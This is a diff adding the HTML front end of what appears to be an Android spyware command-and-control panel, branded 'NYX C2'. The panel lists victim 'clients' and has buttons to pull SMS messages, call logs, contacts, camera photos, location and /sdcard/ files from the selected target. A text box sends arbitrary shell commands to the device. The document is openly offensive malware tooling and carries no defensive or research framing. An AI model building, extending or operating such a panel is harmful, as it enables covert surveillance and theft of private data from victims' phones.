@@ -1,0 +1,46 @@
+<!DOCTYPE html>
+<html lang="ar" dir="ltr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Nyx Control Panel</title>
+    <link rel="stylesheet" href="/static/style.css">
+    <script src="https://cdn.socket.io/4.7.2/socket.io.min.js"></script>
+</head>
+<body>
+    <div id="app">
+        <aside id="sidebar">
+            <div class="logo">👑 NYX C2</div>
+            <div id="clients-list"></div>
+        </aside>
+        
+        <main id="main-panel">
+            <header>
+                <h2 id="active-target">No Target Selected</h2>
+                <div class="status-dot" id="status-dot"></div>
+            </header>
+
+            <div id="quick-actions">
+                <button onclick="sendCmd('PERMS_CHECK')">🛡️ Check Permissions</button>
+                <button onclick="sendCmd('PERMS_REQUEST')">🔔 Request Permissions</button>
+                <button onclick="sendCmd('DEVICE')">📱 Device Info</button>
+                <button onclick="sendCmd('SMS_INBOX')">✉️ SMS Inbox</button>
+                <button onclick="sendCmd('CALL_LOGS')">📞 Call Logs</button>
+                <button onclick="sendCmd('CONTACTS')">👥 Contacts</button>
+                <button onclick="sendCmd('CAMERA|front')">📸 Front Cam</button>
+                <button onclick="sendCmd('CAMERA|back')">📷 Back Cam</button>
+                <button onclick="sendCmd('LOCATION')">📍 Location</button>
+                <button onclick="sendCmd('FILES_LIST|/sdcard/')">📁 /sdcard/</button>
+            </div>
+
+            <div id="terminal"></div>
+
+            <div id="input-area">
+                <input type="text" id="cmd-input" placeholder="Type command (e.g. SHELL|ls -la)..." autocomplete="off">
+                <button onclick="sendManual()">Send</button>
+            </div>
+        </main>
+    </div>
+    <script src="/static/app.js"></script>
+</body>
+</html>
